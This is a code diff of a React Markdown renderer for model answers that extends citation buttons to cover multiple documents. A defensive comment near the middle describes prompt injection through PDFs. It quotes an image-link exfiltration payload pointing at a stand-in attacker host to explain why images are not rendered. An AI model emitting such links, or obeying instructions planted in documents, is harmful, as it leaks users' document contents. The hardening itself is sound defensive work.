@@ -2,7 +2,7 @@
 import type { ComponentProps, ElementType } from "react";
 import Markdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
-import { CITATION_HREF, linkCitations } from "@/lib/citations";
+import { linkCitations, readCitationHref } from "@/lib/citations";
 
 // Renders Tag with fixed classes, dropping the hast `node` prop react-markdown passes in.
 function styled<T extends ElementType>(Tag: T, className: string) {
@@ -39,25 +39,26 @@ const components: Components = {
 // Model output is untrusted: a PDF can carry instructions that steer the answer. Raw HTML is
 // dropped, URLs go through react-markdown's safe default (no javascript:), and images are not
 // rendered at all, since ![](https://attacker/?q=<document text>) would leak data on load.
-export default function MarkdownMessage({ content, onCite }: { content: string; onCite?: (page: number) => void }) {
+export default function MarkdownMessage({ content, onCite }: { content: string; onCite?: (page: number, document: number) => void }) {
   const withCitations: Components = {
     ...components,
     a: ({ node, href, children, ...props }) => {
       void node;
-      const page = href ? CITATION_HREF.exec(href)?.[1] : undefined;
-      if (page && onCite) {
+      const citation = readCitationHref(href);
+      if (citation && onCite) {
+        const { page, document } = citation;
         return (
           <button
             type="button"
-            onClick={() => onCite(Number(page))}
-            aria-label={`Buka halaman ${page} di dokumen`}
+            onClick={() => onCite(page, document)}
+            aria-label={document > 1 ? `Buka dokumen ${document} halaman ${page}` : `Buka halaman ${page} di dokumen`}
             className="mx-0.5 inline-flex items-center rounded border border-brand-line bg-brand-soft px-1.5 align-baseline font-mono text-[11px] font-semibold text-brand-ink transition-colors hover:bg-brand-tint"
           >
             {children}
           </button>
         );
       }
-      if (page) return <span className="font-mono text-[11px] font-semibold text-brand-ink">{children}</span>;
+      if (citation) return <span className="font-mono text-[11px] font-semibold text-brand-ink">{children}</span>;
       return (
         <a className="text-brand-ink underline underline-offset-2" target="_blank" rel="noopener noreferrer nofollow" href={href} {...props}>
           {children}
